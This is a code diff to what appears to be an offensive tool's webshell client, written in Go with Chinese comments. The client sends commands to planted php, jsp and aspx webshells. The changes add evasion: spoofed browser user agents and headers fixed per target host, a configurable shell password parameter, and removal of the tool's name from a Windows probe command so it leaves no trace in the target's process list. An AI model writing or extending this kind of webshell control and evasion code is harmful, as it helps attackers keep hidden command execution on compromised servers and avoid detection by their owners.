@@ -27,6 +27,8 @@ import (
 	"strings"
 	"sync"
 	"time"
+
+	"github.com/Autumn-27/artex/agent"
 )
 
 // ChunkSize 是文件读写的分块大小（64KB 原文,base64 后约 85KB)。
@@ -85,6 +87,11 @@ type HTTPShell struct {
 
 	client *http.Client
 	enc    *encTransport // 加密马（phpenc/jspenc）传输层；nil = 期 1a 明文表单
+
+	// 目标侧出站指纹（agent/fingerprint.go）：ua 按 shell URL 稳定分配、hdr 是
+	// 浏览器常见头。策略关闭时 ua 回旧 "Mozilla/5.0 (ARTEX)"、hdr 为 nil（旧行为）。
+	ua  string
+	hdr map[string]string
 }
 
 // DirectHTTPClient 返回平台直连 HTTP 客户端：显式不走 HTTP_PROXY 等 env 代理
@@ -102,7 +109,8 @@ func DirectHTTPClient(timeout time.Duration) *http.Client {
 }
 
 // NewHTTPShell 由已知参数构造会话（DB 恢复路径：马型已探测过，不重复探测）。
-// lang: php / phpcmd / jsp / aspx。password 为空默认 "cmd"。
+// lang: php / phpcmd / jsp / aspx。password 为空取指纹策略的默认口令参数名
+// （默认 "cmd"，可配；见 agent/fingerprint.go）。
 func NewHTTPShell(shellURL, password, lang string) (*HTTPShell, error) {
 	s := &HTTPShell{
 		url:      strings.TrimSpace(shellURL),
@@ -111,8 +119,12 @@ func NewHTTPShell(shellURL, password, lang string) (*HTTPShell, error) {
 		client:   DirectHTTPClient(0),
 	}
 	if s.password == "" {
-		s.password = "cmd"
+		s.password = agent.WebshellPassParam()
 	}
+	// 指纹一次算定：同一条马整段生命周期同一个 UA，不随请求换。种子取 host：
+	// 同一目标上的多条马、以及 enrich 的探测，UA 都落在同一个值上，不自己给自己
+	// 制造「同站两副面孔」。
+	s.ua, s.hdr = agent.TargetUAForSeed(fingerprintSeed(s.url)), agent.TargetHeaders()
 	switch s.lang {
 	case "php":
 		s.kind, s.platform = "http_php", "linux"
@@ -229,6 +241,28 @@ func RestoreHTTPShell(id int64, sec Secret) (*HTTPShell, error) {
 
 // ---------------- 传输 ----------------
 
+// fingerprintSeed 把 shell URL 折成指纹种子：取 host（无 host 时退回整串）。
+func fingerprintSeed(raw string) string {
+	if u, err := url.Parse(raw); err == nil && u.Host != "" {
+		return u.Host
+	}
+	return raw
+}
+
+// applyFingerprint 往出站请求上贴目标侧指纹(UA + 浏览器常见头)。ua 为空不设
+// UA;hdr 为 nil(策略关闭)时保持旧行为,调用点显式设的 Content-Type 不动。
+func applyFingerprint(req *http.Request, ua string, hdr map[string]string) {
+	if ua != "" {
+		req.Header.Set("User-Agent", ua)
+	}
+	for k, v := range hdr {
+		req.Header.Set(k, v)
+	}
+}
+
+// setFingerprint 是本会话的 applyFingerprint 绑定。
+func (s *HTTPShell) setFingerprint(req *http.Request) { applyFingerprint(req, s.ua, s.hdr) }
+
 // post 发一次表单 POST。网络层失败统一 *Error;响应体截断读取。
 // 加密马（s.enc != nil）改走加密传输：同一 payload 经 op=exec 密文通道。
 func (s *HTTPShell) post(ctx context.Context, fields url.Values, timeout time.Duration) (string, error) {
@@ -254,7 +288,7 @@ func (s *HTTPShell) postH(ctx context.Context, fields url.Values, timeout time.D
 		return "", nil, opError("http", "构造请求失败: %v", err)
 	}
 	req.Header.Set("Content-Type", "application/x-www-form-urlencoded")
-	req.Header.Set("User-Agent", "Mozilla/5.0 (ARTEX)")
+	s.setFingerprint(req)
 	resp, err := s.client.Do(req)
 	if err != nil {
 		return "", nil, opError("http", "HTTP 请求失败（马不可达：目标宕机/超时/连接重置）: %v", err)
@@ -508,7 +542,9 @@ func (s *HTTPShell) probe(ctx context.Context) (ProbeInfo, error) {
 // (sh 原样输出 %VAR%，不符）。
 func echoProbeCommand(m sentinel, platform string) (cmd, want string) {
 	if platform == "windows" {
-		return "echo " + m.start + "%ARTEX_PROBE_UNSET%" + m.end, m.start + m.end
+		// 未定义变量名不带 artex 字样(cmd.exe 会把 %VAR% 原样输出,这段进目标
+		// 进程命令行,是最便宜可读的指纹面)。
+		return "echo " + m.start + "%PROBE_UNSET%" + m.end, m.start + m.end
 	}
 	return "echo " + m.start + "$((40+2))" + m.end + " 2>&1", m.start + "42" + m.end
 }
